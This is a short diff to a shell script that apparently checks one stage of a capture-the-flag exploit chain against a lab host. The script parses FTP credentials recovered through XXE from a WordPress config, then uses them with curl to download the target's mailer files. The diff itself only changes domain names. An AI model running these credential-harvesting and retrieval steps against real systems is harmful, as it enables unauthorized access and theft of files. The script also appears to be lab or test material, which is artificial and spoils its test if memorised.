@@ -62,7 +62,7 @@ test -s "$config"
 ftp_user="$(sed -n "s/^[[:space:]]*define( 'FTP_USER', '\([^']*\)' );/\1/p" "$config" | head -n 1)"
 ftp_password="$(sed -n "s/^[[:space:]]*define( 'FTP_PASS', '\([^']*\)' );/\1/p" "$config" | head -n 1)"
 ftp_host="$(sed -n "s/^[[:space:]]*define( 'FTP_HOST', '\([^']*\)' );/\1/p" "$config" | head -n 1)"
-[ "$ftp_user" = "metapress.htb" ] && [ "$ftp_host" = "ftp.metapress.htb" ] && [ -n "$ftp_password" ] || {
+[ "$ftp_user" = "metapress.ttp" ] && [ "$ftp_host" = "ftp.metapress.ttp" ] && [ -n "$ftp_password" ] || {
   echo "XXE-recovered FTP configuration is incomplete" >&2; exit 1;
 }
 
@@ -70,7 +70,7 @@ stage="FTP mailer retrieval"
 curl --fail --silent --show-error --max-time 20 \
   --ftp-skip-pasv-ip --user "${ftp_user}:${ftp_password}" \
   "ftp://${host}:${ftp_port}/mailer/send_email.php" > "$tmp/mailer.php"
-grep -Fq 'jnelson@metapress.htb' "$tmp/mailer.php"
+grep -Fq 'jnelson@metapress.ttp' "$tmp/mailer.php"
 curl --fail --silent --show-error --max-time 15 --ftp-skip-pasv-ip \
   --user "${ftp_user}:${ftp_password}" "ftp://${host}:${ftp_port}/mailer/PHPMailer/VERSION" > "$tmp/phpmailer-version.txt"
 grep -Fxq '6.6.3' "$tmp/phpmailer-version.txt"
